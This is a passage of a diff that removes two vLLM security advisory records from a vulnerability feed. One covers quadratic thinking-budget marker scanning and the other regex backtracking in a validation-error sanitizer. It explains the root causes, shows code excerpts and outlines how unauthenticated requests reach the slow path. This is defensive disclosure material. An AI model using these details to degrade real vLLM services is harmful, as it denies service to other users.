-      "description": "### Summary\nIn vLLM v0.26.0, the change merged in [PR #45984 / commit `ed908cf0a`](https://github.com/vllm-project/vllm/commit/ed908cf0a08af20839b82dc0638dae91b1ad630b) to fix `thinking_token_budget` enforcement after natural `</think>` re-entry deleted the incremental start/end-marker search cursors previously added by [PR #46425 / commit `7f99e80c3`](https://github.com/vllm-project/vllm/commit/7f99e80c3b69e11bb3a257a90aacbb2af182816c). The replacement code creates a new slice of the growing output-token history and searches that entire slice on every decode step, turning marker tracking from incremental processing into quadratic work in the generated length.\n\nRequests that use a thinking-token budget can cause MRV1 to repeatedly rescan generated token history. Because the sampler is shared, this work can delay unrelated requests.\n\n### Details\nBackground and regression boundary\n\nThe thinking-budget state machine must locate reasoning start and end markers while output tokens are appended one decode step at a time.\n\n[PR #46425 / commit `7f99e80c3`](https://github.com/vllm-project/vllm/pull/46425) optimized this path by adding:\n\n- `_find_last_sequence_index_from(..., search_start)`;\n- independent `start_search_pos` and `end_search_pos` cursors; and\n- overlap of `marker_length - 1` tokens so markers split across decode steps remain detectable.\n\nWith those cursors, already-searched history is not searched again. The relevant file in the v0.25.0 release is byte-identical to the parent of `ed908cf0a`, and direct candidate-position counting shows linear growth.\n\n[PR #45984 / commit `ed908cf0a`](https://github.com/vllm-project/vllm/pull/45984) subsequently fixed a correctness problem in which a second thinking block was not budget-enforced after the model naturally emitted `</think>`. While changing the state transitions for natural end and re-entry, the commit removed `_find_last_sequence_index_from`, `start_search_pos`, and `end_search_pos`. This commit is included in vLLM v0.26.0.\n\nThe correctness goal of PR #45984 is valid. The vulnerability is caused by losing incremental search while implementing that goal; a fix should preserve natural re-entry behavior while restoring bounded incremental marker detection.\n\n#### Root cause: repeated full-history slicing and scanning\n\nIn the incremental implementation used by v0.25.0, the search begins near the previous cursor:\n\n```python\noutput_tok_ids = state.get(\"output_tok_ids\", [])\nseq_len = len(self.think_start_token_ids)\nstart_thinking = self._find_last_sequence_index_from(\n    output_tok_ids,\n    self.think_start_token_ids,\n    max(scan_offset, state[\"start_search_pos\"] - (seq_len - 1)),\n)\nif start_thinking == -1:\n    state[\"start_search_pos\"] = len(output_tok_ids)\n```\n\nThe corresponding v0.26.0 code in [`thinking_budget_state.py`](https://github.com/vllm-project/vllm/blob/568afb3a13806beb53bb2e6bd518269357b237c0/vllm/v1/sample/thinking_budget_state.py#L230-L256) is:\n\n```python\nif state[\"start_thinking\"] == -1:\n    scan_offset = state.get(\"scan_offset\", 0)\n    output_slice = state.get(\"output_tok_ids\", [])[scan_offset:]\n    start_thinking = self._find_last_sequence_index(\n        output_slice, self.think_start_token_ids\n    )\n    if start_thinking >= 0:\n        start_thinking += scan_offset\n    state[\"start_thinking\"] = start_thinking\n\nif state[\"end_thinking\"] == -1:\n    scan_offset = state.get(\"scan_offset\", 0)\n    output_slice = state.get(\"output_tok_ids\", [])[scan_offset:]\n    end_thinking = self._find_last_sequence_index(\n        output_slice, self.think_end_token_ids\n    )\n```\n\n`_find_last_sequence_index()` performs a backwards linear search:\n\n```python\nfor i in range(len(target_list) - len(token_ids), -1, -1):\n    if target_list[i : i + len(token_ids)] == token_ids:\n        return i\n```\n\nFor a request whose generated tokens do not contain either reasoning marker, both marker positions remain `-1`. At decode step `k`, v0.26.0 therefore:\n\n1. copies an output slice of length approximately `k` for the start marker;\n2. linearly searches that slice;\n3. copies another slice of length approximately `k` for the end marker; and\n4. linearly searches the second slice.\n\nAcross an `L`-token generation, the cumulative work is:\n\n```text\nW(L) = sum(k=1..L) O(k) = O(L^2)\n```\n\nThe list slicing itself is also linear and allocates a new list, so the regression is not limited to comparisons inside the search loop.\n\n#### Request reachability\n\nThis is reachable through the normal OpenAI-compatible API and does not require an internal Python call or malformed input:\n\n```text\nPOST /v1/completions\n  -> CompletionRequest.thinking_token_budget\n  -> SamplingParams.thinking_token_budget\n  -> ThinkingBudgetStateHolder.sync_batch()\n  -> ThinkingBudgetStateHolder.update_state() on each sampling step\n  -> _update_think_state()\n  -> repeated output-history slice and marker search\n```\n\nA request enters this path when the server has a reasoning configuration and the request specifies a thinking-token budget. The scan repeats when the generated history contains neither reasoning marker.\n\n### Impact\nThis is a **CWE-407: Inefficient Algorithmic Complexity** vulnerability causing cross-request partial availability degradation.\n\nAn untrusted, unauthenticated client can use valid requests to trigger disproportionate quadratic CPU-side history processing during decoding. Because this work occurs in the shared sampling path, it increases latency and reduces effective throughput for unrelated requests—including those that do not use `thinking_token_budget`—materially degrading service quality for other users and causing recoverable partial availability degradation through the normal inference API.\n\nThe impact is recoverable service degradation. Service latency returned to baseline after the workload ended.\n\n### Affected versions\n\nvLLM versions `>= 0.26.0, < 0.34.0` are affected when using MRV1. Model Runner V1 (MRV1) was deprecated and later removed in vLLM v0.34.0. That release removes the affected code path.\n\nA fix for this was introduced in https://github.com/vllm-project/vllm/pull/63373.",
-      "published": "2026-11-29T08:15:27Z",
-      "updated": "2026-11-29T08:15:27Z",
-      "cvss": 5.3,
-      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
-      "severity": "medium",
-      "cpes": [],
-      "packages": [
-        "pip:vllm"
-      ],
-      "vendor_products": [
-        "vllm-project/vllm"
-      ],
-      "references": [
-        "https://github.com/vllm-project/vllm/security/advisories/GHSA-497v-rww5-557q"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "repo-advisory"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-11-29T11:00:08.130416+00:00",
-      "matched": [
-        "vllm"
-      ],
-      "match_type": "exact",
-      "tier": 3,
-      "score": 25.6,
-      "level": "low",
-      "score_breakdown": {
-        "popularity": 10,
-        "cvss": 10.6,
-        "unauth_network": 5
-      },
-      "ai_analysis": ""
-    },
-    {
-      "id": "GHSA-f2g9-pmwr-xwc7",
-      "aliases": [],
-      "title": "Validation error path sanitizer regex denial of service",
-      "description": "# Validation error path sanitizer regex denial of service\n\n## Summary\n\nSynchronous file-path redaction in validation-error responses can consume excessive CPU and stall a vLLM API worker.\n\n## Technical Details\n\nThe validation-error handler passes rejected input through `sanitize_message()` before sending the response. The path-redaction regex can backtrack excessively while searching that text. This work runs synchronously on the API worker.\n\n## Impact\n\nDeployments that expose affected validation endpoints can experience degraded availability or denial of service.\n\n## Affected Package/Versions\n\n- Package ecosystem: `pip`\n- Package name: `vllm`\n- Affected versions: `>= 0.26.0, < 0.34.0`\n- Patched version: `0.34.0`\n\n## Advisory History\n\nThe affected sanitizer was introduced in [#46415](https://github.com/vllm-project/vllm/pull/46415). Earlier reports about regular-expression processing in structured-output backends cover a separate validation path.\n\n## References\n\n- [`sanitize_message` at the tested revision](https://github.com/vllm-project/vllm/blob/7e724dca897dda9e3fd05abcfe5b0f6d77c564b1/vllm/entrypoints/serve/utils/api_utils.py#L312-L320)\n- [`validation_exception_handler` at the tested revision](https://github.com/vllm-project/vllm/blob/7e724dca897dda9e3fd05abcfe5b0f6d77c564b1/vllm/entrypoints/serve/utils/server_utils.py#L498-L541)\n- [OpenAI API registration of `validation_exception_handler`](https://github.com/vllm-project/vllm/blob/7e724dca897dda9e3fd05abcfe5b0f6d77c564b1/vllm/entrypoints/openai/api_server.py#L284-L299)\n- [vLLM pull request #46415](https://github.com/vllm-project/vllm/pull/46415)\n- [GHSA-rwxx-mrjm-wc2m / CVE-2026-55574](https://github.com/advisories/GHSA-rwxx-mrjm-wc2m)\n- [vLLM pull request #45118](https://github.com/vllm-project/vllm/pull/45118)\n- [GHSA-48jh-3gj7-fg8v](https://github.com/advisories/GHSA-48jh-3gj7-fg8v)\n- [CWE-1333: Inefficient Regular Expression Complexity](https://cwe.mitre.org/data/definitions/1333.html)\n- [CVSS v3.1 specification](https://www.first.org/cvss/v3.1/specification-document)\n\nA fix for this was introduced in https://github.com/vllm-project/vllm/pull/52120.",
-      "published": "2026-11-29T12:51:51Z",
-      "updated": "2026-11-29T12:51:51Z",
-      "cvss": 5.3,
-      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
-      "severity": "medium",
-      "cpes": [],
-      "packages": [
-        "pip:vllm"
-      ],
-      "vendor_products": [
-        "vllm-project/vllm"
-      ],
-      "references": [
-        "https://github.com/vllm-project/vllm/security/advisories/GHSA-f2g9-pmwr-xwc7"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "repo-advisory"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-11-29T19:14:29.380493+00:00",
-      "matched": [
-        "vllm"
-      ],
-      "match_type": "exact",
-      "tier": 3,
-      "score": 25.6,
-      "level": "low",
-      "score_breakdown": {
-        "popularity": 10,
-        "cvss": 10.6,
-        "unauth_network": 5
       },
       "ai_analysis": ""
     },
